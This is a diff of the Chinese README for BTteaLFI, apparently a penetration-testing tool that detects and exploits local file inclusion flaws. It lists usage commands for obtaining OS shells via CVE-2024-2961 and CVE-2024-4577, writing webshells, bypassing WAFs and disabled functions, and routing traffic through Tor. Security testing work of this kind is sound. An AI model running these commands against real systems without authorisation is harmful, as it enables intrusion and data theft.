@@ -1,29 +1,110 @@
-本專案採用 GNU 通用公共授權 v2.0 (GPLv2) 授權。
-詳情請參閱"LICENSE.txt"文件。
 
-當前版本為 `v3.0#beta.19`，有關更新日誌，請參閱 `ChangeLog.md`。
+本專案採用 [GNU General Public License v2.0 (GPLv2)](LICENSE.txt) 授權。
+
+目前版本：`v3.0#beta.19`，有關變更日誌，請參閱ChangeLog.md。
+
+## 免責聲明
+
+本工具僅供合法的安全測試與研究使用。未經授權對目標進行攻擊是違法行為。使用者須自行承擔一切法律責任。
+
 
 <div align="center">
 
-# bttealfi
-![](data/img/logo.png)
+# BTteaLFI
+
+![BTteaLFI](data/img/logo.png)
+
+**自動化 LFI 漏洞偵測與利用工具 — 專為滲透測試人員設計**
+
+[![Python 3.x](https://img.shields.io/badge/python-3.x-blue.svg)](https://www.python.org/)
+[![License: GPLv2](https://img.shields.io/badge/license-GPLv2-red.svg)](LICENSE.txt)
+[![Version](https://img.shields.io/badge/version-v3.0%23beta.19-green.svg)](ChangeLog.md)
+
+[English](README.md) | **繁體中文**
 
 </div>
 
+---
 
 
-bttealfi 是一款開源滲透測試工具，可自動偵測並利用LFI漏洞，有豐富的參數，他使用一些內文檢測技術來嘗試挖掘潛在弱點，並且使用了與sqlmap相似的參數，如果滲透測試人員非常了解LFI弱點，您可以利用CVE-2024-4577來列舉文件(如果因WAF導致無法RCE)，或者具有SQL注入到LFI的權限，此工具可節省部分時間在列舉或下載文件，使其進一步洩漏目標資訊與弱點。
+BTteaLFI 是一款開源滲透測試工具，能自動偵測並利用 Local File Inclusion（LFI）漏洞。採用類似 sqlmap 的操作方式，支援 12 種檢測技術，從基礎檔案讀取到 RCE（遠端程式碼執行）一站完成。
 
-# 截圖
-![](data/img/bttealfi_screenshot.png)
+純 Python 實作，**零外部依賴**，clone 即用。
 
-# 安裝
 
-`git clone https://github.com/BTtea/BTteaLFI.git`
 
-僅支援 Python 3.x 版本
+## 螢幕截圖
+![Full scan](data/img/readfile.png)
 
-# 使用
+
+## 功能特色
+
+| 分類 | 說明 |
+|------|------|
+| **12 種檢測技術** | 絕對路徑 (AP)、相對路徑 (RP)、php://filter (PHP_F)、後綴截斷 (ST)、Wrapper (WRAP)、RFI、SSRF、Race Condition (RC)、Session Upload Progress (SUP)、pearcmd.php (PEAR)、PHP CGI (CGI)、Gopherus (GOP) |
+| **互動式 OS Shell** | 7 種 RCE 方法，含 CVE-2024-2961 glibc iconv 堆利用（自動下載 libc、掃描記憶體佈局、三層攻擊策略） |
+| **CVE-2024-4577** | PHP CGI 參數注入（`%AD` soft hyphen 繞過），支援 Windows 環境下的檔案讀取與 RCE |
+| **互動式 LFI Shell** | 快速遍歷目標檔案系統，支援 php://filter base64 自動解碼、`--dump` 本地下載 |
+| **代理與匿名** | HTTP/SOCKS4/SOCKS5 代理、代理輪替、Tor 匿名網路，相容 Burp Suite |
+| **Burp Suite 整合** | 支援載入 raw HTTP request 檔案（`-r`），代理模式自動調高 timeout |
+| **Tamper 腳本** | 自定義繞過 WAF 規則，支援多腳本串接 |
+| **Session 管理** | 自動儲存掃描結果，避免重複測試 |
+| **零依賴** | 純 Python stdlib 實作，不需要 `pip install` |
+
+## 安裝
+
+僅需 Python 3.x，無需安裝任何套件。
+
+```bash
+git clone https://github.com/BTtea/BTteaLFI.git
+cd BTteaLFI
+python bttealfi.py -h
+```
+
+## 操作演示
+
+### 完整掃描 — 自動偵測可用技術
+![Full scan](data/img/readfile.png)
+
+### 互動式 LFI Shell
+![lfi-shell](data/img/lfi-shell.png)
+
+### CVE-2024-2961 — glibc iconv 堆溢出取得 OS Shell
+![CVE-2024-2961 os-shell](data/img/readfile_2_os-shell(cve-2024-2961).png)
+
+### CVE-2024-4577 — PHP CGI 參數注入取得 OS Shell (Windows)
+![CVE-2024-4577 os-shell](data/img/CVE-2024-4577.png)
+
+
+## 快速開始
+
+```bash
+# 基本掃描
+python bttealfi.py -u "http://target/vuln.php?page=" --batch
+
+# POST 參數
+python bttealfi.py -u "http://target/vuln.php" --data "page=" --batch
+
+# JSON 參數
+python bttealfi.py -u "http://target/vuln.php" --data '{"page":""}' --batch
+
+# 基本掃描（注入點以 * 標記）
+python bttealfi.py -u "http://target/vuln.php?page=*" --batch
+
+# 載入 Burp Suite 匯出的 raw request
+python bttealfi.py -r request.txt --batch
+
+# 取得互動式 OS Shell（自動選擇最佳 RCE 方式）
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --batch
+
+# 互動式 LFI Shell（快速讀取目標檔案）
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --batch
+```
+
+## 使用說明
+
+<details>
+<summary>完整參數列表</summary>
 
 ```
 $ python bttealfi.py -h
@@ -32,13 +113,17 @@ $ python bttealfi.py -h
     /  ┣┫ ┃ ╋┏┓┏┓┃ ┣ ┃
  . /   ┻┛ ┻ ┗┗ ┗┻┗┛┻ ┻  https://github.com/BTtea/BTteaLFI
 
-optional arguments:
+options:
   -h, --help            show this help message and exit
+  --technique TECHNIQUE
+                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, GOP, RC, SUP, PEAR, CGI
+  --skip-technique SKIP_TECHNIQUE
+                        Skip specified testing techniques (e.g. --skip-technique AP,ST)
   -p PARAM              Specify parameters
   --skip PARAM          skip parameters
 
 Target:
-  -u URL, --url URL     input URL
+  -u, --url URL         input URL
   -r REQUESTFILE        Load HTTP request from a file (e.g. saved from Burp Suite)
   --data DATA           POST data
   --force-ssl           Force usage of SSL/HTTPS for requests (useful with -r)
@@ -50,58 +135,46 @@ General:
 Request:
   --method METHOD       Method
   --cookie COOKIE       cookie session
-  -H HEADER, --header HEADER
-                        headers
+  -H, --header HEADER   headers
   --random-agent        Use randomly selected HTTP User-Agent header value
   --tamper TAMPER       tamper file
-  --timeout Number      等待網頁回應的秒數，預設 5 秒（使用代理時自動提高至 30 秒）
-  --retries Number      連線失敗重試次數，預設 5
-  --proxy PROXY         使用代理（例如 --proxy "http://127.0.0.1:8080"
-                        或 --proxy "socks5://127.0.0.1:9050"）
-  --proxy-cred CRED     代理認證（username:password）
-  --proxy-file FILE     從檔案載入代理清單（輪替使用）
-  --tor                 透過 Tor 匿名網路（預設 SOCKS5 127.0.0.1:9050）
-  --tor-port PORT       設定 Tor 代理埠（預設 9050）
-  --tor-type TYPE       設定 Tor 代理類型：SOCKS4、SOCKS5、HTTP（預設 SOCKS5）
-  --check-tor           確認 Tor 是否正常運作
+  --timeout Number      Time to wait for the web page response, default is 5 seconds (30 when using proxy)
+  --retries Number      Number of retries on connection failure, default is 5
+  --proxy PROXY         Use a proxy (e.g. --proxy "http://127.0.0.1:8080" or --proxy "socks5://127.0.0.1:9050")
+  --proxy-cred PROXY_CRED
+                        Proxy authentication credentials (username:password)
+  --proxy-file PROXY_FILE
+                        Load proxy list from file for round-robin rotation
+  --tor                 Use Tor anonymity network (default: SOCKS5 127.0.0.1:9050)
+  --tor-port TOR_PORT   Set Tor proxy port (default: 9050)
+  --tor-type {SOCKS4,SOCKS5,HTTP}
+                        Set Tor proxy type (default: SOCKS5)
+  --check-tor           Check that Tor is used properly
 
 Testing:
   --prefix PREFIX       Specify prefix
   --suffix SUFFIX       Specify suffix
-  --technique TECHNIQUE
-                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, GOP, RC, SUP, PEAR, CGI
-  --skip-technique TECHNIQUE
-                        跳過指定的測試技術（例如 --skip-technique AP,ST）。
-                        與 --technique 互斥
-  --php-wrap PHP_WRAP   'php://filter' 的預設測試關鍵字
+  --php-wrap PHP_WRAP   Default test keywords for 'php://filter'
   --suffix-ext SUFFIX_EXT
-                        include() 自動附加的副檔名（例如 --suffix-ext .php）
-  --rc-count NUMBER     Max race condition attempts for RC/SUP techniques.
-                        Default: 500
-  --tmp-dir DIR         自訂 RC/SUP webshell 暫存目錄
-                        （例如 --tmp-dir /tmp 或 --tmp-dir C:/xampp/tmp）
+                        Forced file extension appended by include() (e.g. --suffix-ext .php)
+  --rc-count RC_COUNT   Max race condition attempts for RC/SUP techniques. Default: 500
+  --tmp-dir TMP_DIR     Custom temp directory for RC/SUP webshell placement (e.g. --tmp-dir /tmp or --tmp-dir C:/xampp/tmp)
   --level {1,2,3}       File type detection level. Default: 1
   --backend-app {all,php,aspx,jsp}
                         Web backend technology (php, aspx, jsp). Default: all.
   --os-shell            Prompt for an interactive OS command shell via RCE
-  --web-root WEB_ROOT   Web document root path for webshell upload (e.g. /var/www/html).
-                        Auto-detected if omitted
+  --web-root WEB_ROOT   Web document root path for webshell upload (e.g. /var/www/html). Auto-detected if omitted
   --direct-pwn          Skip webshell upload and use direct command execution mode (CVE-2024-2961)
   --lfi-shell           Prompt for an interactive LFI shell
   --move Number         Number of path traversal levels, default is 8
   --path-depth Number   Traversal range for testing LFI path depth, default is 0
-  --st-range MAX-MIN    Suffix truncation test range (e.g. 4096-3900).
-                        Default: 4096-4000 for Linux, 256-100 for Windows
-  --phpinfo URL         URL of a phpinfo() page on the target for race
-                        condition attacks (e.g. http://target/info.php)
-  --phpinfo-req FILE    載入 phpinfo 的原始 HTTP 請求檔案（Burp Suite 格式）。
-                        當 phpinfo 需要 POST 參數或自訂標頭時使用
-  --callback-host HOST  Your IP/hostname reachable from the target for
-                        out-of-band RFI/SSRF detection (e.g. 192.168.1.100)
-  --callback-port PORT  Fixed port for the SSRF callback listener.
-                        Default: random port in 49152-65535
+  --st-range MAX-MIN    Suffix truncation test range (e.g. 4096-3900). Default: 4096-4000 for Linux, 256-100 for Windows
+  --phpinfo URL         URL of a phpinfo() page on the target for race condition attacks (e.g. http://target/info.php)
+  --phpinfo-req FILE    Load raw HTTP request file for phpinfo (Burp Suite style). Use when phpinfo requires POST parameters or custom headers
+  --callback-host HOST  Your IP/hostname reachable from the target for out-of-band SSRF detection (e.g. 192.168.1.100)
+  --callback-port PORT  Fixed port for the SSRF callback listener. Default: random port in 49152-65535
   --callback-timeout SECONDS
-                        RFI/SSRF 回呼等待秒數。預設：5
+                        Seconds to wait for RFI/SSRF callback. Default: 5
   --skip-xss            Skip XSS payload testing
   --test-skip Prompt    Skip payload tests for the specified prompt.
 
@@ -124,208 +197,116 @@ Miscellaneous:
   --os OS type          Specify the backend operating system
 ```
 
-* 基本參數，注入點請用'*'標記
+</details>
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch`
+#### 指定技術
 
-  * POST
+```bash
+# 僅測試指定技術
+python bttealfi.py -u "http://target/vuln.php?page=" --technique RFI,SSRF --callback-host 192.168.1.100 --batch
 
-    `python bttealfi.py -u "http://target/vuln.php" --data "page=*" --batch`
-  
-  * JSON
+# 跳過指定技術（與 --technique 互斥）
+python bttealfi.py -u "http://target/vuln.php?page=" --skip-technique AP,ST --batch
 
-    `python bttealfi.py -u "http://target/vuln.php" --data '{"page":"*"}' --batch`
+# 後綴截斷自訂範圍
+python bttealfi.py -u "http://target/vuln.php?page=" --technique ST --st-range 4096-3900 --batch
 
-* 清除該域名下的所有 session 紀錄
+# PHP CGI 參數注入（CVE-2012-1823 / CVE-2024-4577）
+python bttealfi.py -u "http://target/vuln.php?page=" --technique CGI --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-session`
+#### RCE 與 OS Shell
 
-* 僅清除當前 URL 路徑與參數的 session 紀錄
+```bash
+# 自動選擇最佳 RCE 方式取得 OS Shell
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-current-session`
+# 指定 webshell 上傳目錄
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --web-root /var/www/html --batch
 
-* 僅測試不讀取也不儲存 session 資料（同 sqlmap 的 `--fresh-queries`）
+# 跳過 webshell 上傳，直接使用 CVE-2024-2961 命令執行
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --direct-pwn --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --fresh-queries`
+# 條件競爭攻擊（需 phpinfo 頁面）
+python bttealfi.py -u "http://target/vuln.php?page=" --phpinfo http://target/phpinfo.php --technique AP,RP,RC,SUP --batch
+```
 
-* 你可以加上 -v 參數來設定顯示的訊息詳細內容 [0-6]
+#### LFI Shell
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3`
+```bash
+# 互動式 LFI Shell
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --batch
 
-* 你可以透過參數--move來設置路徑移動的深度，預設為8
+# 搭配內容過濾與本地下載
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --detect-prefix "前綴" --detect-suffix "後綴" --dump --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --move 8`
+#### 代理與匿名
 
-  如果你已經知道路徑深度，不想遍歷，可以使用 `--path-depth`。所有技術（RC、SUP、ST、PEAR、os-shell）都會自動套用此深度
+```bash
+# HTTP 代理（相容 Burp Suite）
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "http://127.0.0.1:8080" --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --path-depth 3`
+# 代理認證
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "http://127.0.0.1:8080" --proxy-cred "user:pass" --batch
 
-* 你可以使用--test-skip 來指定提示訊息來跳過不想測試的負載，例如info中出現passwd或relative path access的訊息
+# 代理輪替
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy-file proxies.txt --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --test-skip "passwd,relative path access"`
+# SOCKS5 代理
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "socks5://127.0.0.1:9050" --batch
 
-* 你可以透過新增前後綴來自定義注入的payload
+# Tor 匿名網路
+python bttealfi.py -u "http://target/vuln.php?page=" --tor --check-tor --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --prefix "test/" --suffix "%00"`
+#### Session 管理
 
-* 如果目標存在WAF或者過濾器，可以使用參數 --tamper 來飲用以定義的繞過腳本，你也可以自己根據規則撰寫並使工具引用，如須繞過多種規則也可以將腳本用逗號隔開一起使用(腳本轉換使用先進先出)
+```bash
+# 清除該域名所有 session
+python bttealfi.py -u "http://target/vuln.php?page=" --flush-session --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --tamper dotslashobfuscate,base64encode`
+# 僅清除當前 URL 的 session
+python bttealfi.py -u "http://target/vuln.php?page=" --flush-current-session --batch
 
-* 當你成功利用目標並列出payload時，可以使用 --lfi-shell 參數來方便列舉目標系統上的檔案
+# 不讀取也不儲存 session（同 sqlmap 的 --fresh-queries）
+python bttealfi.py -u "http://target/vuln.php?page=" --fresh-queries --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell`
+## 支援的技術
 
-  如果目標的回應訊息太多多餘資訊，影響原本獲取的文件內容，可配合使用 --detect-prefix 與 --detect-suffix 來指定要捕捉的內容範圍
+| 代碼 | 技術 | 說明 |
+|------|------|------|
+| AP | Absolute Path | 絕對路徑直接存取 |
+| RP | Relative Path | `../` 路徑穿越 |
+| PHP_F | php://filter | 透過 PHP filter wrapper 讀取原始碼（base64 自動解碼） |
+| ST | Suffix Truncation | 利用 OS 路徑長度上限截斷後綴（Linux 4096 / Windows 256） |
+| WRAP | Wrapper Detection | 偵測 `data://`、`expect://`、`input://` 等 PHP wrappers |
+| RFI | Remote File Inclusion | 遠端檔案包含（Out-of-Band 回呼偵測） |
+| SSRF | Server-Side Request Forgery | 伺服器端請求偽造偵測 |
+| RC | Race Condition | phpinfo() 條件競爭利用（需 `--phpinfo`） |
+| SUP | Session Upload Progress | PHP Session Upload Progress 條件競爭 |
+| PEAR | pearcmd.php | 利用 PEAR 安裝器寫入 webshell |
+| CGI | PHP CGI Injection | CVE-2012-1823 / CVE-2024-4577 參數注入 |
+| GOP | Gopherus | gopher:// 協議利用 |
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell --detect-prefix "內容前綴" --detect-suffix "內容後綴"`
+## OS Shell RCE 方法
 
-  如果不需要顯示內容，或者你可能只是要下載一些二進制文件，可以配合使用 --dump 參數來將輸入的檔案自動儲存至本地
+當偵測到可利用的漏洞後，`--os-shell` 會依序嘗試以下 RCE 方法：
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell --dump`
+1. **data:// wrapper** — 直接執行 PHP 程式碼
+2. **php://filter + CVE-2024-2961** — glibc iconv 堆溢出，不需要外連
+3. **php://input** — POST body 注入
+4. **phpinfo() Race Condition** — 條件競爭寫入暫存檔
+5. **Session Upload Progress** — PHP session 條件競爭
+6. **pearcmd.php** — PEAR 安裝器寫入 webshell
+7. **CVE-2024-4577 / CVE-2012-1823** — PHP CGI 參數注入
 
-* 載入 Burp Suite 匯出的 raw HTTP request 檔案
+支援 `disable_functions` 繞過：當 `system()` 被禁用時，自動嘗試 `passthru()`、`exec()`、`shell_exec()`、`popen()`、`proc_open()` 等替代函數。
 
-  `python bttealfi.py -r request.txt --batch`
 
-  強制使用 HTTPS：
+## 致謝
 
-  `python bttealfi.py -r request.txt --force-ssl --batch`
-
-* 指定測試技術
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique RFI,SSRF --callback-host 192.168.1.100 --batch`
-
-* 跳過指定的測試技術（與 `--technique` 互斥）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --skip-technique AP,ST --batch`
-
-* 調整 RFI/SSRF 回呼等待時間（預設 5 秒）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique RFI,SSRF --callback-host 192.168.1.100 --callback-timeout 10 --batch`
-
-* 自訂後綴截斷測試範圍
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique ST --st-range 4096-3900 --batch`
-
-* 僅測試 PHP wrappers
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique WRAP --batch`
-
-* 條件競爭攻擊（需要 phpinfo 頁面）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --batch`
-
-* Session Upload Progress 條件競爭（不需要 `--phpinfo`）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique SUP --batch`
-
-  搭配 phpinfo 自動偵測 session 設定：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique SUP --batch`
-
-* 當 phpinfo 需要 POST 參數或自訂標頭時（Burp Suite 原始請求檔案）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo-req phpinfo.req --technique RC --batch`
-
-* 調整 RC/SUP 技術的最大競爭次數
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --rc-count 500 --batch`
-
-* 利用 pearcmd.php（需要 PHP Docker 且 register_argc_argv=On）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --batch`
-
-  config-create 方式不需要外連；install 方式需要 `--callback-host`：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --callback-host 192.168.1.100 --batch`
-
-* 測試 PHP CGI 參數注入（CVE-2012-1823 / CVE-2024-4577）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique CGI --batch`
-
-* 透過 RCE 取得互動式 OS 命令 shell
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --batch`
-
-  指定 webshell 上傳的網站根目錄路徑：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --web-root /var/www/html --batch`
-
-* 跳過 webshell 上傳，直接使用命令執行模式（CVE-2024-2961）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --direct-pwn --batch`
-
-* 透過代理傳輸流量（HTTP/SOCKS4/SOCKS5，相容 Burp Suite）
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy "http://127.0.0.1:8080" --batch`
-
-  使用代理認證：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy "http://proxy:8080" --proxy-cred "user:pass" --batch`
-
-  從檔案載入代理清單（輪替使用）：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy-file proxies.txt --batch`
-
-* 透過 Tor 匿名網路傳輸流量
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --tor --check-tor --batch`
-
-  自訂 Tor 埠號與代理類型：
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --tor --tor-port 9150 --tor-type SOCKS5 --batch`
-
-* 指定 RC/SUP webshell 暫存目錄
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --tmp-dir /tmp --batch`
-
-# 一些演示截圖
-#### 使用除錯參數
-![](data/img/debug.png)
-
-#### 自定義前後綴
-![](data/img/prefix_suffix.png)
-
-#### 使用`--lfi-shell`參數來快速遍歷檔案內容
-![](data/img/lfi_shell.png)
-
-#### 使用`--detect-prefix`來定義前綴用以限制捕捉的內容，並使用`--dump`來將取得的內容儲存在本地(不顯示)，並且使用`--answer`來定義有出現提問時來指定所選的回應
-![](data/img/lfi_shell_detect_prefix_dump_answer.png)
-
-
-# 心得筆記
-sqlmap 真的是一個完美且優秀的工具，使我在透上工作變化的便利且快速，然而卻沒有一個針對 LFI 的自化工具真正讓我覺得好用，並且我也厭厭倦了每次發現 LFI 的弱點都需要重新設計利用，因此，我開發的這個專案並根據自身經驗，參考sqlmap的運行機制，每完成一個功能就越來越覺得 sqlmap 是一個真正厲害且優秀的工具。
-
-~~然而，此專案與非我預期的結果，有很多我想實現，但尚未實現進階的功能（皆因自身程式設計經驗不足所導致後期程式碼困難以保護），事情上，我將計劃備進階第四次重構😉~~
-
-已於2026/12/08使用claude Opus 4.6協助維護，專案的維護與開發取得巨大的進展。
-
-
-# 未來開發目標
-* ~~重構程式碼並將可以模組化的功能以及冗長的寫法進行優化~~ ✅ v3.0#beta.01
-* ~~新增4096(linux)與256(windows)後綴截斷測試技術~~ ✅ v3.0#beta.03
-* ~~新增RFI，SSRF測試技術~~ ✅ v3.0#beta.03
-* ~~新增各種包裝器偵測技術~~ ✅ v3.0#beta.03
-* ~~新增參數 -r~~ ✅ v3.0#beta.03
-* ~~新增參數 --phpinfo~~ ✅ v3.0#beta.04
-* ~~新增關鍵參數 --os-shell~~ ✅ v3.0#beta.05
-* ~~--os-shell功能衍伸~~ ✅ v3.0#beta.06：
-  * ~~可根據所有已檢測到的技術進行每種技術的RCE利用~~ ✅ v3.0#beta.05
-  * ~~新增pearcmd.php的偵測與利用~~ ✅ v3.0#beta.05
-  * ~~新增CVE-2012-1823的偵測與利用~~ ✅ v3.0#beta.05
-  * ~~新增CVE-2024-4577的偵測與利用~~ ✅ v3.0#beta.05
-  * ~~新增CVE-2024-2961的偵測與利用~~ ✅ v3.0#beta.06（完整堆利用 + 三層策略）
-  * ~~新增phpinfo.php的條件競爭利用~~ ✅ v3.0#beta.04
-  * ~~新增Session Upload Progress的條件競爭利用~~ ✅ v3.0#beta.04
-* ~~將 `os_shell.py` 拆分為模組化 `lib/os_shell/` 套件~~ ✅ v3.0#beta.17
-* ~~建立連線抽象層（`lib/connection.py`）以支援未來代理/Tor 功能~~ ✅ v3.0#beta.17
-* ~~多函數 RCE 備援（`disable_functions` 繞過）~~ ✅ v3.0#beta.16
-* ~~新增代理支援（`--proxy`、`--proxy-cred`、`--proxy-file`）~~ ✅ v3.0#beta.18
-* ~~新增 Tor 支援（`--tor`、`--tor-port`、`--tor-type`、`--check-tor`）~~ ✅ v3.0#beta.18
-
-
-# 致謝
-* 感謝`onefiresticks`協助指導程式碼架構設計
-* 感謝`fzwww`協助優化部分源碼
-* 感謝`r888800009`協助指導第四次重構模組化建議
+- [onefiresticks](https://github.com/onefiresticks) — 程式碼架構設計指導
+- [fzwww](https://github.com/fzwww) — 部分源碼優化
+- [r888800009](https://github.com/r888800009) — 第四次重構模組化建議
